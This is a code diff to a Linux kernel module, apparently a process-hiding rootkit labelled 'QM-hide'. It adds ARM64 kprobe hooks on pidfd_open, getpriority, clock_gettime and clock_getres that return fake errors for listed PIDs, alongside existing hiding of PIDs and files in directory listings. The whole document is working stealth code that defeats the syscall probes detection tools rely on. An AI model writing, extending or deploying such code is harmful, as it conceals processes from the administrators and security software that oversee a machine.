@@ -8,6 +8,8 @@
 #include <linux/dcache.h>
 #include <linux/err.h>
 #include <linux/file.h>
+#include <uapi/linux/pidfd.h>
+#include <uapi/linux/resource.h>
 #include <linux/string.h>
 #include <linux/slab.h>
 #include <linux/limits.h>
@@ -109,6 +111,18 @@ static bool name_is_hidden_file(const char *name, int namlen,
 	return false;
 }
 
+static bool pid_is_hidden(pid_t pid)
+{
+	int i;
+
+	if (pid <= 0)
+		return false;
+	for (i = 0; i < READ_ONCE(hidden_pid_count); i++)
+		if (READ_ONCE(hidden_pids[i]) == pid)
+			return true;
+	return false;
+}
+
 static bool name_is_hidden_pid(const char *name, int namlen)
 {
 	pid_t v = 0;
@@ -126,10 +140,7 @@ static bool name_is_hidden_pid(const char *name, int namlen)
 			return false;
 		v = v * 10 + d;
 	}
-	for (i = 0; i < READ_ONCE(hidden_pid_count); i++)
-		if (READ_ONCE(hidden_pids[i]) == v)
-			return true;
-	return false;
+	return pid_is_hidden(v);
 }
 static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 {
@@ -497,12 +508,88 @@ static int qm_pid_revalidate_pre(struct kprobe *p, struct pt_regs *regs)
 	return 1;
 }
 
+#if defined(CONFIG_ARM64)
+static struct pt_regs *qm_wrap_regs(struct pt_regs *regs)
+{
+	return (struct pt_regs *)(uintptr_t)regs->regs[0];
+}
+
+static int qm_skip_syscall(struct pt_regs *regs, long ret)
+{
+	regs->regs[0] = (unsigned long)ret;
+	regs->pc = regs->regs[30];
+	return 1;
+}
+
+static bool qm_pid_clock_hidden(int clock_id)
+{
+	unsigned int type = (unsigned int)clock_id & 3U;
+
+	if (((unsigned int)clock_id & 4U) || type > 2U)
+		return false;
+	return pid_is_hidden((pid_t)~(clock_id >> 3));
+}
+
+static int qm_pidfd_open_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *sys = qm_wrap_regs(regs);
+	unsigned long allowed = PIDFD_NONBLOCK;
+
+	(void)p;
+	if (!sys)
+		return 0;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 12, 0)
+	allowed |= PIDFD_THREAD;
+#endif
+	if (sys->regs[1] & ~allowed)
+		return 0;
+	if (!pid_is_hidden((pid_t)sys->regs[0]))
+		return 0;
+	g_QM_hide_hits++;
+	return qm_skip_syscall(regs, -ESRCH);
+}
+
+static int qm_getpriority_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *sys = qm_wrap_regs(regs);
+
+	(void)p;
+	if (!sys || sys->regs[0] != PRIO_PROCESS)
+		return 0;
+	if (!pid_is_hidden((pid_t)sys->regs[1]))
+		return 0;
+	g_QM_hide_hits++;
+	return qm_skip_syscall(regs, -ESRCH);
+}
+
+static int qm_clock_gettime_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *sys = qm_wrap_regs(regs);
+
+	(void)p;
+	if (!sys || !qm_pid_clock_hidden((int)sys->regs[0]))
+		return 0;
+	g_QM_hide_hits++;
+	return qm_skip_syscall(regs, -EINVAL);
+}
+#endif
+
 static struct kretprobe g_pid_readdir_krp;
 static struct kprobe g_pid_lookup_kp;
 static struct kprobe g_pid_revalidate_kp;
 static int g_pid_readdir_reg;
 static int g_pid_lookup_reg;
 static int g_pid_revalidate_reg;
+#if defined(CONFIG_ARM64)
+static struct kprobe g_pid_pidfd_kp;
+static struct kprobe g_pid_getpriority_kp;
+static struct kprobe g_pid_clock_gettime_kp;
+static struct kprobe g_pid_clock_getres_kp;
+static int g_pid_pidfd_reg;
+static int g_pid_getpriority_reg;
+static int g_pid_clock_gettime_reg;
+static int g_pid_clock_getres_reg;
+#endif
 
 static int ensure_pid_registered(void)
 {
@@ -546,8 +633,63 @@ static int ensure_pid_registered(void)
 			g_pid_revalidate_kp.addr = NULL;
 		}
 	}
+#if defined(CONFIG_ARM64)
+	if (!g_pid_pidfd_reg) {
+		memset(&g_pid_pidfd_kp, 0, sizeof(g_pid_pidfd_kp));
+		g_pid_pidfd_kp.symbol_name = "__arm64_sys_pidfd_open";
+		g_pid_pidfd_kp.pre_handler = qm_pidfd_open_pre;
+		if (register_kprobe(&g_pid_pidfd_kp) == 0)
+			g_pid_pidfd_reg = 1;
+		else {
+			pr_info("[QM-hide] __arm64_sys_pidfd_open 挂不上\n");
+			g_pid_pidfd_kp.addr = NULL;
+		}
+	}
+	if (!g_pid_getpriority_reg) {
+		memset(&g_pid_getpriority_kp, 0,
+		       sizeof(g_pid_getpriority_kp));
+		g_pid_getpriority_kp.symbol_name = "__arm64_sys_getpriority";
+		g_pid_getpriority_kp.pre_handler = qm_getpriority_pre;
+		if (register_kprobe(&g_pid_getpriority_kp) == 0)
+			g_pid_getpriority_reg = 1;
+		else {
+			pr_info("[QM-hide] __arm64_sys_getpriority 挂不上\n");
+			g_pid_getpriority_kp.addr = NULL;
+		}
+	}
+	if (!g_pid_clock_gettime_reg) {
+		memset(&g_pid_clock_gettime_kp, 0,
+		       sizeof(g_pid_clock_gettime_kp));
+		g_pid_clock_gettime_kp.symbol_name =
+			"__arm64_sys_clock_gettime";
+		g_pid_clock_gettime_kp.pre_handler = qm_clock_gettime_pre;
+		if (register_kprobe(&g_pid_clock_gettime_kp) == 0)
+			g_pid_clock_gettime_reg = 1;
+		else {
+			pr_info("[QM-hide] __arm64_sys_clock_gettime 挂不上\n");
+			g_pid_clock_gettime_kp.addr = NULL;
+		}
+	}
+	if (!g_pid_clock_getres_reg) {
+		memset(&g_pid_clock_getres_kp, 0,
+		       sizeof(g_pid_clock_getres_kp));
+		g_pid_clock_getres_kp.symbol_name =
+			"__arm64_sys_clock_getres";
+		g_pid_clock_getres_kp.pre_handler = qm_clock_gettime_pre;
+		if (register_kprobe(&g_pid_clock_getres_kp) == 0)
+			g_pid_clock_getres_reg = 1;
+		else {
+			pr_info("[QM-hide] __arm64_sys_clock_getres 挂不上\n");
+			g_pid_clock_getres_kp.addr = NULL;
+		}
+	}
+#endif
 	g_pid_probe_count = g_pid_readdir_reg + g_pid_lookup_reg +
 			    g_pid_revalidate_reg;
+#if defined(CONFIG_ARM64)
+	g_pid_probe_count += g_pid_pidfd_reg + g_pid_getpriority_reg +
+			     g_pid_clock_gettime_reg + g_pid_clock_getres_reg;
+#endif
 	g_QM_hide_probes = hide_gd_n + kp_filldir_n + g_pid_probe_count;
 	return g_pid_probe_count ? 0 : -ENOENT;
 }
@@ -664,6 +806,24 @@ int unhide_all(void)
 		unregister_kprobe(&g_pid_revalidate_kp);
 		g_pid_revalidate_reg = 0;
 	}
+#if defined(CONFIG_ARM64)
+	if (g_pid_pidfd_reg) {
+		unregister_kprobe(&g_pid_pidfd_kp);
+		g_pid_pidfd_reg = 0;
+	}
+	if (g_pid_getpriority_reg) {
+		unregister_kprobe(&g_pid_getpriority_kp);
+		g_pid_getpriority_reg = 0;
+	}
+	if (g_pid_clock_gettime_reg) {
+		unregister_kprobe(&g_pid_clock_gettime_kp);
+		g_pid_clock_gettime_reg = 0;
+	}
+	if (g_pid_clock_getres_reg) {
+		unregister_kprobe(&g_pid_clock_getres_kp);
+		g_pid_clock_getres_reg = 0;
+	}
+#endif
 	g_pid_probe_count = 0;
 	while (hide_gd_n > 0) {
 		struct kretprobe *krp = &hide_gd_krp[--hide_gd_n];
